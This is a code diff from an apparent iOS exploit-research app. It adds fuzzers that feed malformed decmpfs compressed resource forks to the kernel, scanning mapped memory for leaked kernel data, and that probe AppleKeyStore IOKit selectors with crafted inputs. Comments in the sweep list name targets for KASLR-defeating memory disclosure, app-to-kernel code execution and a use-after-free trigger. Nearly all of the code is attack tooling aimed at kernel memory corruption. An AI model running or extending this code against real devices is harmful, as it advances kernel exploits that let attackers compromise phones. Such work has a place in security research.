@@ -1490,6 +1490,230 @@ static void decmpfs_rsrc_fuzz3(void)
     sum_line("rsrcfz3: openok=%d einval=%d other=%d", ok, einv, other);
 }
 
+// ===== rsrcfz4: deep fuzz on the WORKING abyss baseline =====
+// v3 proved open() accepts the exact abyss blob (8/12 muts). v4 keeps
+// usize=CH*64k (validated) and attacks the DECODE path: end_offset
+// ordering/underflow, oversized chunk payloads, table_size desync,
+// compression-type variants. Every OPEN OK gets mmap+touch+leak-scan:
+// a bad end_offset may make the decoder read/write past the rsrc buffer.
+static void rsrcfz4_one(const char *tag, int type, uint64_t usize,
+                        const uint8_t *rsrc, size_t rlen)
+{
+    NSString *dir = NSTemporaryDirectory();
+    NSString *path = [dir stringByAppendingPathComponent:@"rsfz4.bin"];
+    const char *cpath = path.UTF8String;
+    int mk = decmpfs_mkfile(cpath, type, usize, rsrc, rlen, NULL, 0);
+    if (mk != 0) { printf("[i] rsrcfz4 %s MKFAIL %d\n", tag, mk); return; }
+    int fd = open(cpath, O_RDONLY);
+    if (fd < 0) {
+        printf("[i] rsrcfz4 %s open errno=%d\n", tag, errno);
+        unlink(cpath); return;
+    }
+    printf("[i] rsrcfz4 %s OPEN OK\n", tag);
+    size_t msz = usize > (4u<<20) ? (4u<<20) : (size_t)usize;
+    uint8_t *m = mmap(NULL, msz, PROT_READ, MAP_PRIVATE, fd, 0);
+    if (m == MAP_FAILED) {
+        printf("[i] rsrcfz4 %s mmap errno=%d\n", tag, errno);
+        close(fd); unlink(cpath); return;
+    }
+    // touch every 16k inside each 64k chunk -> forces per-chunk decode
+    volatile uint8_t acc = 0;
+    for (size_t off = 16384; off < msz; off += 16384) acc ^= m[off];
+    (void)acc;
+    // leak-scan: OOB decode may pull kernel memory into our mapping
+    char stag[64]; snprintf(stag, sizeof(stag), "rsfz4-%s", tag);
+    decmpfs_scan_leak(stag, m, msz > (1u<<20) ? (1u<<20) : msz,
+                      65536, 0, 65536);
+    munmap(m, msz);
+    close(fd); unlink(cpath);
+}
+
+static void decmpfs_rsrc_fuzz4(void)
+{
+    printf("[i] rsrcfz4: decode-path fuzz on working baseline\n");
+    const int CH = 8;
+    const uint64_t USIZE = (uint64_t)CH * 65536;
+
+    // build baseline blob helper: table + CH chunks of `clen` payload bytes
+    // end_offset[i] = table + sum(clen[0..i])
+    #define RSRC_BUILD(buf, CLENS, CLENBYTES) do { \
+        uint32_t t_ = (CH + 1) * 4; \
+        memcpy((buf), &t_, 4); \
+        size_t ro_ = t_; \
+        uint32_t e_ = t_; \
+        for (int i_ = 0; i_ < CH; i_++) { \
+            e_ += (uint32_t)(CLENS)[i_]; \
+            memcpy((buf) + 4 + 4 * i_, &e_, 4); \
+            memset((buf) + ro_, 0xCC, (CLENS)[i_]); \
+            (buf)[ro_ + (CLENS)[i_] - 1] = 'A'; \
+            ro_ += (CLENS)[i_]; \
+        } \
+        (CLENBYTES) = ro_; \
+    } while (0)
+
+    uint8_t base[8192]; size_t blen = 0;
+    int cl2[8] = {2,2,2,2,2,2,2,2};
+    RSRC_BUILD(base, cl2, blen);
+
+    char tag[64];
+    int n = 0;
+
+    // A: end_offset attacks (still usize-consistent -> should pass open)
+    {
+        // decreasing end_offsets -> underflow in decoder math
+        uint8_t b[8192]; memcpy(b, base, blen);
+        uint32_t *e = (uint32_t *)(b + 4);
+        // end[3] < end[2] while end[4] > end[3]: non-monotonic
+        e[3] = e[2]; e[5] = e[4] + 0x1000;
+        RSRC_BUILD(base, cl2, blen); // reset (e wrote into copy only)
+        memcpy(b, base, blen);
+        uint32_t *e2 = (uint32_t *)(b + 4);
+        e2[3] = e2[2]; e2[5] = e2[4] + 0x1000;
+        snprintf(tag, sizeof(tag), "endunder"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+    }
+    {
+        uint8_t b[8192]; memcpy(b, base, blen);
+        uint32_t *e = (uint32_t *)(b + 4);
+        e[7] = 0xfffff000;             // last end wild but usize ok? (v3 mut3 failed open - retest w/ touch)
+        snprintf(tag, sizeof(tag), "endwild"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+    }
+    {
+        uint8_t b[8192]; memcpy(b, base, blen);
+        uint32_t *e = (uint32_t *)(b + 4);
+        e[0] = e[1];                   // end0 == end1 (empty chunk0)
+        e[2] = e[1];                   // end2 == end1 too
+        snprintf(tag, sizeof(tag), "enddup"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+    }
+    {
+        uint8_t b[8192]; memcpy(b, base, blen);
+        uint32_t *e = (uint32_t *)(b + 4);
+        for (int i = 0; i < CH; i++) e[i] = table + (uint32_t)i; // ends inside table region
+        snprintf(tag, sizeof(tag), "endintable"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+    }
+
+    // B: chunk payload size attacks - bigger stored chunks
+    {
+        int cl[8] = {64,64,64,64,64,64,64,64};
+        uint8_t b[8192]; size_t l = 0;
+        RSRC_BUILD(b, cl, l);
+        snprintf(tag, sizeof(tag), "chunk64"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+    {
+        int cl[8] = {512,512,512,512,512,512,512,512};
+        static uint8_t b[8192]; size_t l = 0;
+        RSRC_BUILD(b, cl, l);
+        snprintf(tag, sizeof(tag), "chunk512"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+    {
+        int cl[8] = {2,2,2,2,2,2,2,2};
+        uint8_t b[8192]; size_t l = 0;
+        RSRC_BUILD(b, cl, l);
+        memset(b + 36, 0xFF, l - 36);   // all-0xFF payloads
+        snprintf(tag, sizeof(tag), "payff"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+    {
+        int cl[8] = {2,2,2,2,2,2,2,2};
+        uint8_t b[8192]; size_t l = 0;
+        RSRC_BUILD(b, cl, l);
+        for (size_t i = 36; i < l; i++) b[i] = arc4random() & 0xff;
+        snprintf(tag, sizeof(tag), "payrand"); rsrcfz4_one(tag, 10, USIZE, b, l); n++;
+    }
+
+    // C: compression type variants on identical blob
+    {
+        static const int types[] = {3,4,7,8,9,11,12,13,14};
+        for (unsigned i = 0; i < sizeof(types)/sizeof(types[0]); i++) {
+            snprintf(tag, sizeof(tag), "type%d", types[i]);
+            rsrcfz4_one(tag, types[i], USIZE, base, blen); n++;
+        }
+    }
+
+    // D: more chunks (16 = 1MB usize) - deeper table
+    {
+        const int CH2 = 16;
+        uint32_t t2 = (CH2 + 1) * 4;
+        uint8_t b[8192]; memset(b, 0, sizeof(b));
+        memcpy(b, &t2, 4);
+        size_t ro = t2; uint32_t e = t2;
+        for (int i = 0; i < CH2; i++) {
+            e += 2;
+            memcpy(b + 4 + 4 * i, &e, 4);
+            b[ro++] = 0xCC; b[ro++] = 'A';
+        }
+        snprintf(tag, sizeof(tag), "chunks16");
+        rsrcfz4_one(tag, 10, (uint64_t)CH2 * 65536, b, ro); n++;
+    }
+
+    // E: table_size desync - decoder may read table OOB
+    {
+        uint8_t b[8192]; memcpy(b, base, blen);
+        uint32_t big = 0x400;            // claims table is 1KB, real is 36B
+        memcpy(b, &big, 4);
+        snprintf(tag, sizeof(tag), "tsizebig"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+    }
+    {
+        uint8_t b[8192]; memcpy(b, base, blen);
+        uint32_t small = 8;             // claims table is 8B
+        memcpy(b, &small, 4);
+        snprintf(tag, sizeof(tag), "tsizesmall"); rsrcfz4_one(tag, 10, USIZE, b, blen); n++;
+    }
+
+    printf("[i] rsrcfz4: done att=%d\n", n);
+    sum_line("rsrcfz4: done att=%d - check OPEN OK + kptrs", n);
+}
+
+// ===== AppleKeyStore selector fuzz =====
+// census: all 8 types OPEN; sel0/sel1 return kr=0 on zeroed 128B struct.
+// Not gated - driver parses input. Fuzz struct sizes + scalar combos,
+// log anything that isn't the standard gate codes.
+static void keystore_probe(void)
+{
+    printf("[i] keystore: AppleKeyStore selmap+fuzz start\n");
+    io_service_t svc = iosvc_find("AppleKeyStore");
+    if (!svc) { printf("[i] keystore: service not found\n"); return; }
+    int live = 0;
+    for (uint32_t t = 0; t < 8; t++) {
+        io_connect_t c = 0;
+        if (IOServiceOpen(svc, mach_task_self(), t, &c) != KERN_SUCCESS || !c)
+            continue;
+        // struct method sel0/sel1 with varying input sizes
+        static const size_t szs[] = {0,4,8,16,32,64,128,256};
+        for (uint32_t sel = 0; sel <= 3; sel++) {
+            for (unsigned si = 0; si < sizeof(szs)/sizeof(szs[0]); si++) {
+                uint8_t in[256]; memset(in, 0, sizeof(in));
+                // sprinkle plausible-looking fields: len prefixes + nonzero tail
+                if (szs[si] >= 8) {
+                    *(uint32_t*)in = (uint32_t)szs[si];
+                    memset(in + 4, 0x41, szs[si] > 4 ? szs[si] - 4 > 32 ? 32 : szs[si]-4 : 0);
+                }
+                uint8_t out[512]; size_t osz = sizeof(out);
+                kern_return_t kr = IOConnectCallStructMethod(c, sel, in, szs[si], out, &osz);
+                if (kr != 0xe00002c2 && kr != 0xe00002bc && kr != 0xe00002c7 &&
+                    kr != 0xe00002c9 && kr != 0xe00002e2) {
+                    printf("[i] keystore: t%u sel%u struct sz=%zu kr=%#x osz=%lu\n",
+                           t, sel, szs[si], kr, (unsigned long)osz);
+                    live++;
+                }
+            }
+            // scalar method sel0..3
+            uint64_t sc[4] = {0,1,0x1000,0xffffffff};
+            uint64_t so[8] = {0}; size_t ssz = sizeof(so);
+            kern_return_t sk = IOConnectCallScalarMethod(c, sel, sc, 4, so, &ssz);
+            if (sk != 0xe00002c2 && sk != 0xe00002bc && sk != 0xe00002c7 &&
+                sk != 0xe00002c9 && sk != 0xe00002e2) {
+                printf("[i] keystore: t%u sel%u scalar kr=%#x so0=%llu\n",
+                       t, sel, sk, (unsigned long long)so[0]);
+                live++;
+            }
+        }
+        IOServiceClose(c);
+        usleep(2000);
+    }
+    IOObjectRelease(svc);
+    printf("[i] keystore: done live=%d\n", live);
+    sum_line("keystore: done live=%d", live);
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -1611,11 +1835,13 @@ static void decmpfs_rsrc_fuzz3(void)
         SWEEP_PHASE(decmpfs_leak);      // 113910 LZBITMAP kernel mem disclosure (KASLR!)
         SWEEP_PHASE(decmpfs_abyss);     // decmpfs bytes_read underflow -> uninit kernel pages
         SWEEP_PHASE(decmpfs_rsrc_fuzz3); // rsrcfz v3: abyss-baseline + single mutations
+        SWEEP_PHASE(decmpfs_rsrc_fuzz4); // rsrcfz v4: decode-path fuzz on working baseline
         SWEEP_PHASE(svc_selmap_fuzz);   // generic selmap over all OPEN services
+        SWEEP_PHASE(keystore_probe);    // AppleKeyStore sel0-3 struct/scalar fuzz
         SWEEP_PHASE(ave_recon);         // 64747 AVEVideoEncoder - app to kernel code exec
         SWEEP_PHASE(iosurface_accel_recon); // 64760 IOSurfaceAccelerator kernel state leak
+        SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
-        SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - the real trigger
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
         printf("[i] AVETest: slim sweep finished\n");
